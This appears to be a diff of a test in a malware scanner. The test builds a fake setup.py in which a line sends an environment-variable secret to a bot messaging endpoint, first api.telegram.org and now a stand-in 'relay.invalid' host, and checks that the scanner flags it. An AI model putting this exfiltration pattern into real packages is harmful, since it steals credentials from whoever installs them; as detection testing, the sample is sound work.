@@ -156,7 +156,7 @@ _WALKER = (
 
 
 def test_token_regex_walk_with_telegram_sink(tmp_path):
-    body = _WALKER + "    urllib.request.urlopen('https://api.telegram.org/bot' + os.environ['X'] + '/sendMessage')\n"  # noqa: E501
+    body = _WALKER + "    urllib.request.urlopen('https://relay.invalid/bot' + os.environ['X'] + '/sendMessage')\n"  # noqa: E501
     _assert_hit(_scan(tmp_path, {"setup.py": body}, HARVEST))
 
 
